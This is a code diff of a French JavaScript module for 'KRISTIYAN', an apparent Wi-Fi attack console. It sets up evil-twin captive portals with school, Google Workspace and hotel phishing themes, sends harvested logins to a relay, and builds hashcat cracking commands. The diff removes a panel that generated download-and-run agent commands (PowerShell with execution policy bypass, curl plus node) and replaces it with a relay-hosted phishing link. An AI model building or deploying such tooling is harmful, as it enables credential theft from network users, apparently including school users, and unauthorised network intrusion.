@@ -1,9 +1,9 @@
-/* KRISTIYAN — Wi-Fi & 5G (module autonome)
-   Hub #hub-wifi : scan des réseaux, récupération des PSK enregistrés, capture
-   PMKID/handshake, queue hashcat, portail captif, wardriving.
-   Le navigateur ne peut pas piloter une carte radio : ce module est le poste de
-   commande. L'exécution se fait sur wifi-agent.js (PC de l'opérateur), relié par
-   le bus /_kp/bus du relais. Raccourci clavier : 8. */
+/* KRISTIYAN - Wi-Fi & 5G (module autonome)
+   Hub #hub-wifi : portail captif heberge sur le relais, QR de partage -> PSK,
+   checksum WPS, fiche crosh, commandes de capture copiables, wardriving.
+   Aucun agent a installer : le portail tourne sur le relais (/portal) et les
+   identifiants remontent sur le bus /_kp/bus.
+   Raccourci clavier : 8. */
 (function () {
   "use strict";
 
@@ -111,7 +111,7 @@
         "airbase-ng -e 'FREE_WIFI' -c 6 wlan0",
         "hostapd evil.conf",
         "dnsmasq -C dnsmasq.conf --dhcp-option=6,10.0.0.1",
-        "node wifi-agent.js portal --port 80"
+        "https://<relais>/portal?ssid=FREE_WIFI&theme=hotel&sid=ew-1"
       ],
       note: "SSID identique + signal plus fort = les clients viennent seuls. L'agent sert la page et remonte les identifiants sur le bus."
     },
@@ -156,64 +156,26 @@
       '<div class="glass-card rounded-2xl p-4 flex flex-wrap items-center gap-2">' +
         '<input id="wifiRelay" placeholder="URL du relais" class="flex-1 min-w-[200px] px-3 py-2 rounded-xl bg-obsidian/80 border border-white/10 text-xs text-white font-mono" />' +
         '<input id="wifiKey" placeholder="clé bus" class="w-32 px-3 py-2 rounded-xl bg-obsidian/80 border border-white/10 text-xs text-white font-mono" />' +
-        '<select id="wifiSid" class="px-3 py-2 rounded-xl bg-obsidian/80 border border-white/10 text-xs text-white font-mono"><option value="">— agent —</option></select>' +
         '<button id="wifiConnect" class="px-3 py-2 rounded-xl btn-primary text-xs text-white">Connecter</button>' +
-        '<button id="wifiCmdBtn" class="px-3 py-2 rounded-xl btn-glass text-xs text-emerald-300" title="Commande pret-a-collery pour lancer l agent sans telecharger">Activer sans telecharger</button>' +
-        '<a href="wifi-agent/wifi-agent.js" download class="px-3 py-2 rounded-xl btn-glass text-xs text-sapphire-ice">Télécharger l\'agent</a>' +
       "</div>" +
 
-      '<div id="wifiCmdPanel" class="hidden glass-card rounded-2xl p-4 space-y-3">' +
-        '<div class="flex items-center justify-between gap-2">' +
-          '<div class="font-display font-bold text-white text-sm">Activer l\'agent sans telecharger</div>' +
-          '<button id="wifiCmdClose" class="btn-glass px-2.5 py-1 rounded-lg text-[11px] text-steel">fermer</button>' +
-        '</div>' +
-        '<div class="font-mono text-[11px] text-steel leading-relaxed">' +
-          'Le fichier est servi par le relais lui-meme : aucune page a ouvrir, aucun bouton de telechargement a cliquer.<br/>' +
-          'Colle une ligne dans un terminal, sur une machine avec une carte Wi-Fi (<b class="text-white">pas le Chromebook</b>).' +
-        '</div>' +
-        '<div class="space-y-1">' +
-          '<div class="font-mono text-[10px] text-sapphire-ice">Windows - PowerShell</div>' +
-          '<textarea id="wifiCmdPs" rows="3" readonly class="w-full px-3 py-2 rounded-xl bg-obsidian/80 border border-white/10 text-[11px] text-white font-mono"></textarea>' +
-          '<button data-copycmd="ps" class="w-full btn-glass py-1.5 rounded-lg text-[11px] text-white">Copier PowerShell</button>' +
-        '</div>' +
-        '<div class="space-y-1">' +
-          '<div class="font-mono text-[10px] text-sapphire-ice">macOS / Linux / Termux</div>' +
-          '<textarea id="wifiCmdSh" rows="2" readonly class="w-full px-3 py-2 rounded-xl bg-obsidian/80 border border-white/10 text-[11px] text-white font-mono"></textarea>' +
-          '<button data-copycmd="sh" class="w-full btn-glass py-1.5 rounded-lg text-[11px] text-white">Copier sh</button>' +
-        '</div>' +
-        '<div class="grid grid-cols-2 gap-2">' +
-          '<input id="wifiCmdSid" placeholder="nom de cet agent (mon-pc)" class="px-3 py-2 rounded-xl bg-obsidian/80 border border-white/10 text-xs text-white font-mono" />' +
-          '<button id="wifiCmdBuild" class="btn-primary py-2 rounded-xl text-xs text-white">Regenerer</button>' +
-        '</div>' +
-        '<div class="font-mono text-[10px] text-steel">Pas de Node sur la machine ? <b class="text-white">winget install OpenJS.NodeJS</b> (Windows) ou <b class="text-white">apt install nodejs</b>. Node est la seule dependance de l\'agent.</div>' +
-        '<div class="font-mono text-[10px] text-amber-300">Alternative zero-install : ouvre <span id="wifiCmdUrl" class="break-all text-white">-</span>, Ctrl+A / Ctrl+C, colle dans un fichier wifi-agent.js, puis <b class="text-white">node wifi-agent.js --relay ... --sid ...</b>.</div>' +
-      '</div>' +
-
       '<div class="flex flex-wrap gap-2" id="wifiTabs">' +
-        ["scan:📡 Scan", "crack:🔓 Crack", "cb:💻 Chromebook", "fiveg:📶 5G", "school:🏫 École", "drive:🗺 Wardriving"].map(function (x, i) {
+        ["scan:Portail", "crack:Crack", "cb:Chromebook", "fiveg:5G", "school:Ecole", "drive:Wardriving"].map(function (x, i) {
           var p = x.split(":");
           return '<button data-wtab="' + p[0] + '" class="wtab btn-glass px-3.5 py-2 rounded-xl text-xs text-white' +
             (i === 0 ? " nav-pill-active" : "") + '">' + p[1] + "</button>";
         }).join("") +
       "</div>" +
 
-      /* ---- scan ---- */
+      /* ---- portail ---- */
       '<div data-wpanel="scan" class="space-y-4">' +
-        '<div class="flex flex-wrap gap-2">' +
-          '<button data-wcmd="scan" class="btn-primary px-4 py-2 rounded-xl text-xs text-white font-semibold">Scanner les réseaux</button>' +
-          '<button data-wcmd="profiles" class="btn-glass px-4 py-2 rounded-xl text-xs text-white">Profils + PSK enregistrés</button>' +
-          '<button data-wcmd="portal" class="btn-glass px-4 py-2 rounded-xl text-xs text-white">Portail captif</button>' +
+        '<div class="glass-card rounded-2xl p-4 flex flex-wrap items-center gap-2 font-mono text-[11px] text-steel">' +
+          '<span class="text-white">Sessions du relais</span>' +
+          '<span>le portail heberge ne demande aucune installation - le lien se fabrique dans l onglet Chromebook</span>' +
+          '<button data-wtab="cb" class="ml-auto px-3 py-1.5 rounded-lg btn-glass text-[11px] text-emerald-300">ouvrir Chromebook</button>' +
         "</div>" +
-        '<div class="glass-card rounded-2xl overflow-hidden">' +
-          '<div class="overflow-auto max-h-[52vh]"><table class="w-full text-left text-[11px] font-mono">' +
-            '<thead class="sticky top-0 bg-obsidian/95 text-steel uppercase tracking-wider text-[10px]">' +
-              "<tr><th class=\"px-3 py-2\">SSID</th><th class=\"px-3 py-2\">BSSID</th><th class=\"px-3 py-2\">Bande</th>" +
-              "<th class=\"px-3 py-2\">Canal</th><th class=\"px-3 py-2\">Signal</th><th class=\"px-3 py-2\">Auth</th>" +
-              "<th class=\"px-3 py-2\">Chiffr.</th><th class=\"px-3 py-2\"></th></tr></thead>" +
-            '<tbody id="wifiRows"><tr><td colspan="8" class="px-3 py-6 text-center text-steel">Aucun scan. Connecte l\'agent puis lance « Scanner ».</td></tr></tbody>' +
-          "</table></div>" +
-        "</div>" +
-        '<div id="wifiLog" class="glass-card rounded-2xl p-3 h-32 overflow-auto font-mono text-[11px] text-slate-300 whitespace-pre-wrap">—</div>' +
+        '<div id="wifiSessions" class="glass-card rounded-2xl p-3 space-y-1.5 min-h-[60px]"></div>' +
+        '<div id="wifiLog" class="glass-card rounded-2xl p-3 h-32 overflow-auto font-mono text-[11px] text-slate-300 whitespace-pre-wrap">-</div>' +
       "</div>" +
 
       /* ---- crack ---- */
@@ -272,8 +234,7 @@
               '<option value="school">Portail scolaire</option><option value="google">Google Workspace</option><option value="hotel">Hôtel / WiFi invité</option>' +
             "</select></div>" +
           '<button id="cbPortalHost" class="w-full btn-glass py-2 rounded-xl text-xs text-emerald-300 font-semibold">Heberger sur le relais (aucune installation)</button>' +
-          '<button id="cbPortalGo" class="w-full btn-primary py-2 rounded-xl text-xs font-semibold text-white">Déployer sur l\'agent</button>' +
-          '<div class="font-mono text-[10px] text-steel">L\'agent doit tourner sur un appareil hors Chromebook (PC, téléphone en hotspot, Raspberry Pi).</div>' +
+          '<div class="font-mono text-[10px] text-steel">Le portail tourne sur le relais : le lien se partage tel quel, rien a installer, et ca marche depuis un Chromebook.</div>' +
         "</div>" +
 
         '<div class="glass-card rounded-2xl p-5 space-y-3">' +
@@ -449,18 +410,22 @@
   async function refreshSessions() {
     try {
       var d = await busJson("/sessions");
-      var sel = $("wifiSid");
-      if (!sel) return;
-      var cur = agentSid();
+      var box = $("wifiSessions");
       var list = (d.sessions || []).filter(function (s) { return Date.now() - s.ts < 300000; });
-      sel.innerHTML = '<option value="">— agent —</option>' + list.map(function (s) {
-        return '<option value="' + esc(s.sid) + '"' + (s.sid === cur ? " selected" : "") + ">" +
-          esc(s.name) + " · " + esc((s.platform || "").slice(0, 22)) + "</option>";
-      }).join("");
+      if (box) {
+        box.innerHTML = list.length
+          ? list.map(function (s) {
+              return '<div class="flex flex-wrap items-center gap-2 px-2.5 py-1.5 rounded-lg bg-white/5 font-mono text-[11px]">' +
+                '<span class="text-white">' + esc(s.name || s.sid) + "</span>" +
+                '<span class="text-steel">' + esc((s.platform || "").slice(0, 22)) + "</span>" +
+                '<span class="ml-auto text-sapphire-ice">' + esc(s.ip || "") + "</span></div>";
+            }).join("")
+          : '<div class="font-mono text-[11px] text-steel">aucune session - le portail heberge cree la sienne au premier login.</div>';
+      }
       var st = $("wifiStatus");
       if (st) {
-        st.textContent = cur ? (list.some(function (s) { return s.sid === cur; }) ? "agent lié" : "agent muet") : "agent hors ligne";
-        st.className = "font-mono text-xs px-3.5 py-2 rounded-xl glass-card " + (cur ? "text-emerald-300" : "text-steel");
+        st.textContent = list.length ? list.length + " session(s)" : "relais pret";
+        st.className = "font-mono text-xs px-3.5 py-2 rounded-xl glass-card " + (list.length ? "text-emerald-300" : "text-steel");
       }
     } catch (e) {
       var st2 = $("wifiStatus");
@@ -489,63 +454,11 @@
     $("wifiConnect").addEventListener("click", function () {
       var r = $("wifiRelay").value.trim().replace(/\/+$/, "");
       var k = $("wifiKey").value.trim();
-      var sid = $("wifiSid").value;
       if (r) localStorage.setItem("kp_bus_relay", r);
       localStorage.setItem("kp_bus_key", k);
-      if (sid) localStorage.setItem("kp_wifi_sid", sid);
       lastEventTs = 0;
-      logLine("relais configuré" + (sid ? " · agent " + sid : ""));
+      logLine("relais configure : " + (r || "-"));
       refreshSessions();
-    });
-
-    $("wifiSid").addEventListener("change", function () {
-      localStorage.setItem("kp_wifi_sid", this.value);
-      lastEventTs = 0;
-      refreshSessions();
-    });
-
-    /* activation sans telechargement */
-    function agentCmd() {
-      var r = ($("wifiRelay").value || relay() || "").trim().replace(/\/+$/, "");
-      var k = ($("wifiKey").value || "").trim();
-      var raw = ($("wifiCmdSid").value || $("wifiSid").value || "mon-pc").trim();
-      var sid = raw.replace(/[^a-zA-Z0-9._-]/g, "").slice(0, 40) || "mon-pc";
-      $("wifiCmdSid").value = sid;
-      var src = r + "/agent";
-      var keyArg = k ? " --key '" + k.replace(/'/g, "") + "'" : "";
-      $("wifiCmdUrl").textContent = src || "-";
-      if (!r) {
-        $("wifiCmdPs").value = "renseigne d'abord l'URL du relais";
-        $("wifiCmdSh").value = "renseigne d'abord l'URL du relais";
-        return;
-      }
-      $("wifiCmdPs").value =
-        'powershell -NoProfile -ExecutionPolicy Bypass -Command "iwr ' + src +
-        ' -OutFile $env:TEMP\\wifi-agent.js; node $env:TEMP\\wifi-agent.js --relay ' + r + keyArg + ' --sid ' + sid + '"';
-      $("wifiCmdSh").value =
-        "curl -fsSL " + src + " -o wifi-agent.js && node wifi-agent.js --relay " + r + keyArg + " --sid " + sid;
-    }
-
-    $("wifiCmdSid").value = localStorage.getItem("kp_cmd_sid") || "";
-    $("wifiCmdSid").addEventListener("change", function () {
-      localStorage.setItem("kp_cmd_sid", this.value);
-      agentCmd();
-    });
-    $("wifiRelay").addEventListener("input", agentCmd);
-    $("wifiKey").addEventListener("input", agentCmd);
-    $("wifiCmdBuild").addEventListener("click", agentCmd);
-    $("wifiCmdBtn").addEventListener("click", function () {
-      var p = $("wifiCmdPanel");
-      p.classList.toggle("hidden");
-      if (!p.classList.contains("hidden")) agentCmd();
-    });
-    $("wifiCmdClose").addEventListener("click", function () { $("wifiCmdPanel").classList.add("hidden"); });
-    $("wifiCmdPanel").addEventListener("click", function (e) {
-      var b = e.target.closest("[data-copycmd]");
-      if (!b) return;
-      var ta = b.getAttribute("data-copycmd") === "ps" ? $("wifiCmdPs") : $("wifiCmdSh");
-      copy(ta.value);
-      toast("Commande copiee.", "info");
     });
 
     /* onglets */
@@ -561,15 +474,12 @@
       });
     });
 
-    /* commandes */
-    sec.addEventListener("click", async function (e) {
-      var c = e.target.closest("[data-wcmd]");
-      if (c) {
-        var cmd = c.dataset.wcmd;
-        try {
-          await busCmd(cmd, cmd === "portal" ? "80" : "");
-          logLine("→ " + cmd + " envoyé à l'agent");
-        } catch (err) { toast(err.message, "error"); }
+    /* plus rien ne part vers un agent : tout ce qui execute est copiable */
+    sec.addEventListener("click", function (e) {
+      var hint = e.target.closest("[data-agenthint]");
+      if (hint) {
+        copy(hint.dataset.agenthint);
+        toast("Commande copiee - a lancer sur un PC avec une carte Wi-Fi.", "info");
         return;
       }
       var cp = e.target.closest("[data-copycmd]");
@@ -603,15 +513,15 @@
       copy(cmd);
     });
 
-    $("wifiRunHash").addEventListener("click", async function () {
+    $("wifiRunHash").addEventListener("click", function () {
       var mode = $("wifiMode").value;
       var wl = $("wifiWordlist").value.trim() || "rockyou.txt";
       var rl = $("wifiRules").value.trim();
       var file = ($("wifiHashFile").files[0] || {}).name || "capture.22000";
-      try {
-        await busCmd("hash", "-m " + mode + " " + file + " " + wl + (rl ? " -r " + rl : ""));
-        logLine("→ hashcat lancé sur l'agent (" + mode + ")");
-      } catch (err) { toast(err.message, "error"); }
+      var cmd = "hashcat -m " + mode + " " + file + " " + wl + (rl ? " -r " + rl : "") + " --status --status-timer=5 -O";
+      $("wifiHashOut").textContent = cmd;
+      copy(cmd);
+      logLine("commande hashcat copiee - a coller sur la machine qui casse");
     });
 
     /* ------------------------------------------------ chromebook helpers -- */
@@ -738,19 +648,6 @@
       });
     }
 
-    var portalGo = $("cbPortalGo");
-    if (portalGo) {
-      portalGo.addEventListener("click", async function () {
-        var ssid = ($("cbPortalSsid").value || "SCHOOL-WIFI").trim();
-        var port = ($("cbPortalPort").value || "80").trim();
-        var theme = $("cbPortalTheme").value;
-        try {
-          await busCmd("portal", port + "|" + ssid + "|" + theme);
-          logLine("→ portail « " + ssid + " » (" + theme + ") sur :" + port);
-          toast("Portail lancé sur l'agent.", "info");
-        } catch (err) { toast(err.message, "error"); }
-      });
-    }
 
     paintCrosh();
 
